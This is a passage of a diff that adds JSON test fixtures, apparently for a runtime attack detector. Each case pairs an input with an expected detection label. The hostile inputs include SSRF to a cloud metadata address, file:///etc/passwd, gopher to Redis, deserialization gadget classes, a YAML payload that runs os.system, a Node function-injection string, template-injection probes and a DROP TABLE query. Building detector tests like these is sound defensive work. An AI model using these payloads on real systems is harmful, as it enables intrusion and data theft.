+     "where": "redirect",
+     "name": "location",
+     "value": "http://169.254.169.254/latest"
+    }
+   ],
+   "want": "app.web"
+  },
+  {
+   "note": "file address",
+   "call": {
+    "kind": "web",
+    "text": "file:///etc/passwd"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "file:///etc/passwd"
+    }
+   ],
+   "want": "app.web_scheme"
+  },
+  {
+   "note": "gopher address",
+   "call": {
+    "kind": "web",
+    "text": "gopher://127.0.0.1:6379/_X"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "gopher://127.0.0.1:6379/_X"
+    }
+   ],
+   "want": "app.web_scheme"
+  },
+  {
+   "note": "a public address",
+   "call": {
+    "kind": "web",
+    "text": "https://example.com/a.png",
+    "resolved": [
+     "93.184.216.34"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "https://example.com/a.png"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "the app's own internal service",
+   "call": {
+    "kind": "web",
+    "text": "http://10.0.0.7/api?user=bob"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "bob"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "the app's own internal service, value in the path",
+   "call": {
+    "kind": "web",
+    "text": "http://localhost:9200/items/_search"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "items"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "an internal address listed as the app's own",
+   "call": {
+    "kind": "web",
+    "text": "http://localhost:3000/cb",
+    "allow_hosts": [
+     "localhost:3000"
+    ]
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "http://localhost:3000/cb"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "the host is only part of the value",
+   "call": {
+    "kind": "web",
+    "text": "http://10.0.0.7/x"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "110.0.0.70"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a pickle that runs a command",
+   "call": {
+    "kind": "deserialize",
+    "text": "posix.system",
+    "format": "pickle"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "a pickle that runs a command",
+   "call": {
+    "kind": "deserialize",
+    "text": "subprocess.Popen",
+    "format": "pickle"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "a pickle that evaluates code",
+   "call": {
+    "kind": "deserialize",
+    "text": "builtins.eval",
+    "format": "pickle"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "an ordinary pickle",
+   "call": {
+    "kind": "deserialize",
+    "text": "collections.OrderedDict",
+    "format": "pickle"
+   },
+   "inputs": [],
+   "want": ""
+  },
+  {
+   "note": "an ordinary pickle",
+   "call": {
+    "kind": "deserialize",
+    "text": "datetime.datetime",
+    "format": "pickle"
+   },
+   "inputs": [],
+   "want": ""
+  },
+  {
+   "note": "a known Java gadget",
+   "call": {
+    "kind": "deserialize",
+    "text": "org.apache.commons.collections.functors.InvokerTransformer",
+    "format": "java"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "a known Java gadget",
+   "call": {
+    "kind": "deserialize",
+    "text": "com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl",
+    "format": "java"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "an ordinary Java class",
+   "call": {
+    "kind": "deserialize",
+    "text": "java.util.ArrayList",
+    "format": "java"
+   },
+   "inputs": [],
+   "want": ""
+  },
+  {
+   "note": "a known Ruby gadget",
+   "call": {
+    "kind": "deserialize",
+    "text": "Gem::Requirement",
+    "format": "ruby"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "a known Ruby gadget",
+   "call": {
+    "kind": "deserialize",
+    "text": "Gem::Package::TarReader",
+    "format": "ruby"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "an ordinary Ruby class",
+   "call": {
+    "kind": "deserialize",
+    "text": "Gem::Version",
+    "format": "ruby"
+   },
+   "inputs": [],
+   "want": ""
+  },
+  {
+   "note": "a known .NET gadget",
+   "call": {
+    "kind": "deserialize",
+    "text": "System.Windows.Data.ObjectDataProvider, PresentationFramework",
+    "format": "dotnet"
+   },
+   "inputs": [],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "an ordinary .NET type",
+   "call": {
+    "kind": "deserialize",
+    "text": "System.Collections.Generic.List`1[[System.String]]",
+    "format": "dotnet"
+   },
+   "inputs": [],
+   "want": ""
+  },
+  {
+   "note": "a PHP object from the request",
+   "call": {
+    "kind": "deserialize",
+    "text": "O:8:\"Dangling\":1:{s:1:\"a\";s:2:\"id\";}",
+    "format": "php"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "O:8:\"Dangling\":1:{s:1:\"a\";s:2:\"id\";}"
+    }
+   ],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "a PHP object from the request in base64",
+   "call": {
+    "kind": "deserialize",
+    "text": "a:1:{i:0;O:3:\"Foo\":0:{}}",
+    "format": "php"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "YToxOntpOjA7TzozOiJGb28iOjA6e319"
+    }
+   ],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "a PHP array from the request",
+   "call": {
+    "kind": "deserialize",
+    "text": "a:1:{s:1:\"a\";i:1;}",
+    "format": "php"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a:1:{s:1:\"a\";i:1;}"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a PHP object the app stored itself",
+   "call": {
+    "kind": "deserialize",
+    "text": "O:8:\"DateTime\":0:{}",
+    "format": "php"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "hello world"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a YAML object from the request",
+   "call": {
+    "kind": "deserialize",
+    "text": "a: !!python/object/apply:os.system ['id']",
+    "format": "yaml"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a: !!python/object/apply:os.system ['id']"
+    }
+   ],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "ordinary YAML from the request",
+   "call": {
+    "kind": "deserialize",
+    "text": "a: 1\nb: [2, 3]",
+    "format": "yaml"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "a: 1\nb: [2, 3]"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a Node function from the request",
+   "call": {
+    "kind": "deserialize",
+    "text": "{\"a\":\"_$$ND_FUNC$$_function(){}()\"}",
+    "format": "node"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "{\"a\":\"_$$ND_FUNC$$_function(){}()\"}"
+    }
+   ],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "a .NET type name in JSON from the request",
+   "call": {
+    "kind": "deserialize",
+    "text": "{\"$type\":\"System.Windows.Data.ObjectDataProvider, PresentationFramework\"}",
+    "format": "json"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "{\"$type\":\"System.Windows.Data.ObjectDataProvider, PresentationFramework\"}"
+    }
+   ],
+   "want": "app.deserialize"
+  },
+  {
+   "note": "ordinary JSON from the request",
+   "call": {
+    "kind": "deserialize",
+    "text": "{\"$type\":\"Shop.Cart, Shop\",\"n\":1}",
+    "format": "json"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "{\"$type\":\"Shop.Cart, Shop\",\"n\":1}"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello {{7*7}}</p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "{{7*7}}"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello ${7*7}</p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "${7*7}"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello <%= 7*7 %></p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "<%= 7*7 %>"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello #{7*7}</p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "#{7*7}"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello {% import os %}</p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "{% import os %}"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello #set($x=1)</p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "#set($x=1)"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "ordinary value written into the template source",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello Bob Smith, {{ total }}</p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "Bob Smith"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "a value passed to the template",
+   "call": {
+    "kind": "template",
+    "text": "<p>Hello {{ name }}</p>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "{{7*7}}"
+    }
+   ],
+   "want": ""
+  },
+  {
+   "note": "no request value",
+   "call": {
+    "kind": "sql",
+    "text": "SELECT 1; DROP TABLE x -- "
+   },
+   "inputs": [],
+   "want": ""
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "?>Hello <?= 7*7 ?>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "<?= 7*7 ?>"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "attack",
+   "call": {
+    "kind": "template",
+    "text": "?>Hello <?php echo 7*7 ?>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "<?php echo 7*7 ?>"
+    }
+   ],
+   "want": "app.template"
+  },
+  {
+   "note": "xml in a template is no code",
+   "call": {
+    "kind": "template",
+    "text": "<?xml version=\"1.0\"?><a/>"
+   },
+   "inputs": [
+    {
+     "where": "query",
+     "name": "q",
+     "value": "<?xml version=\"1.0\"?>"
+    }
+   ],
+   "want": ""
+  }
+ ]
+}
